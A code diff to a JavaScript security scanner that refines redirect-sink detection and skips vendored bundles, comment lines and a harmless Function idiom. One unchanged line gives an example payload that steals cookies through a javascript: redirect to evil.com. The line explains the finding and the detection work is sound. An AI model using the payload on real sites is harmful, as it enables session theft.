@@ -111,7 +111,7 @@ _DANGEROUS_PATTERNS: List[Tuple[str, re.Pattern, Severity, str, str, str]] = [
     ),
     (
         "location.href assignment from input",
-        re.compile(r"""(?:(?:window\.)?location(?:\.href)?\s*=(?!=)(?!\s*["'`][^"'`]*["'`]\s*(?:[;,\n\r)]|$))|(?:location\.replace|location\.assign|window\.open)\s*\((?!\s*["'`][^"'`]*["'`]\s*\)))"""),
+        re.compile(r"""(?:(?:window\.)?location(?:\.href)?\s*=(?!=)(?!\s*(?:["'`][^"'`]*["'`]\s*(?:[;,\n\r)]|$)|(?:null|undefined|true|false|\d+(?:\.\d+)?)\s*(?:[;,\n\r)]|$)))|(?:location\.replace|location\.assign|window\.open)\s*\((?!\s*["'`][^"'`]*["'`]\s*[,)]))"""),
         Severity.MEDIUM,
         "Dynamic URL redirect — potential open redirect or javascript: URI injection.",
         "Attacker crafts: ?redirect=javascript:fetch('https://evil.com/steal?c='+document.cookie). If the parameter reaches location.href, the JS executes. Even without javascript:, open redirects enable phishing: victim sees trusted domain, gets sent to evil.com login page.",
@@ -355,9 +355,45 @@ class JavaScriptScanner(BaseScanner):
             finding.metadata["occurrences"] = counts[key]
             self._add_finding(finding)
 
+    # Vendored third-party code (source-map-reconstructed
+    # node_modules, known vendor bundles) is not first-party sink
+    # surface: React/core-js/swagger internals otherwise emit
+    # dozens of HIGH POSSIBLE findings (Function("return this"),
+    # framework innerHTML) that bury real sinks. Library-version
+    # and source-map checks still run on vendored files.
+    _VENDOR_BASENAMES = (
+        "swagger-ui-bundle.js",
+        "swagger-ui-standalone-preset.js",
+    )
+
+    @classmethod
+    def _is_vendored(cls, fp: str, url: str) -> bool:
+        for value in (fp or "", url or ""):
+            norm = value.replace("\\", "/").lower()
+            if "/node_modules/" in norm or norm.startswith("node_modules/"):
+                return True
+            base = norm.rsplit("/", 1)[-1].split("#", 1)[0].split("?", 1)[0]
+            if base in cls._VENDOR_BASENAMES:
+                return True
+        return False
+
+    @staticmethod
+    def _is_comment_only(line: str) -> bool:
+        stripped = line.strip()
+        return stripped.startswith(("//", "*", "/*"))
+
+    # Constant global-this idiom, not code injection.
+    _SAFE_FUNCTION_IDIOM = re.compile(
+        r"""\bFunction\s*\(\s*(['"])return this\1\s*\)"""
+    )
+
     def _check_xss_sinks(self, line: str, fp: str, url: str, ln: int) -> None:
+        if self._is_vendored(fp, url) or self._is_comment_only(line):
+            return
         for title, pattern, severity, desc, exploit, cwe in _XSS_SINKS:
             for m in pattern.finditer(line):
+                if title == "Function() constructor" and self._SAFE_FUNCTION_IDIOM.match(line, m.start()):
+                    continue
                 self._add_capped_sink_finding(Finding(
                     severity=severity,
                     category="javascript",
@@ -378,6 +414,8 @@ class JavaScriptScanner(BaseScanner):
                 ))
 
     def _check_dangerous(self, line: str, fp: str, url: str, ln: int) -> None:
+        if self._is_vendored(fp, url) or self._is_comment_only(line):
+            return
         for title, pattern, severity, desc, exploit, cwe in _DANGEROUS_PATTERNS:
             for m in pattern.finditer(line):
                 self._add_capped_sink_finding(Finding(
